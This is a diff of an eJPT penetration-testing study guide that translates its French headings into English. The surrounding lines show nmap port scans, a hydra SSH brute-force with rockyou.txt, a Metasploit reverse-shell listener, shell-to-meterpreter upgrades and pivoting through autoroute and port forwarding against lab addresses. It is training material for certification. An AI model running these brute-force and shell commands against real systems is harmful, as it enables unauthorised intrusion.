@@ -23,7 +23,7 @@ layout:
     visible: true
 ---
 
-# Guide pratique de certification eJPT
+# eJPT Certification Practical Guide
 
 {% hint style="danger" %}
 The **eJPT (eLearnSecurity Junior Penetration Tester)** is a certification for entry into pentesting proposed by eLearnSecurity. It validates fundamental penetration testing skills, including vulnerability recognition, exploitation, and post-exploitation. The exam is **practical** and consists of compromising a simulated environment, making it ideal for beginners wanting to demonstrate their offensive cybersecurity skills.
@@ -60,7 +60,7 @@ nmap --open -sS --min-rate 2000 -p- -n -Pn -vvv 10.10.10.10,20,30,36 -oG allPort
 ```
 {% endcode %}
 
-Extraction des ports ouverts :
+Open port extraction:
 
 {% code overflow="wrap" %}
 ```bash
@@ -68,7 +68,7 @@ grep '[0-9]' allPorts | cut -d '/' -f1 | sort -u | xargs | tr ' '  ','
 ```
 {% endcode %}
 
-* Exemple de sortie : `22,80,135,445,9543,2214`
+* Example output : `22,80,135,445,9543,2214`
 
 Detailed scan of the versions of the detected services:
 
@@ -132,7 +132,7 @@ hydra -l root -P /usr/share/wordlists/rockyou.txt ssh://10.10.10.10
 msfconsole
 ```
 
-Configuration d'un listener :
+Listener configuration:
 
 ```bash
 use multi/handler
@@ -157,13 +157,13 @@ sessions
 
 **Method 1 - Converting a Shell to Meterpreter**
 
-Chargement du module de conversion :
+Loading the conversion module:
 
 ```bash
 use shell_to_meterpreter
 ```
 
-Configuration de la session et du port :
+Session and port configuration:
 
 ```bash
 set LHOST 10.10.10.10
@@ -185,7 +185,7 @@ route add 192.168.100.0/24 2
 
 **Method 2 - Using Highway**
 
-* Chargement du module `autoroute` :
+* Load the `autoroute` module:
 
 ```bash
 use multi/manage/autoroute
@@ -208,7 +208,7 @@ set RHOSTS 192.168.100.21
 run
 ```
 
-### **Metasploit redirection de port**
+### **Metasploit Port Forwarding**
 
 * Added a forward port to access a remote service:
 
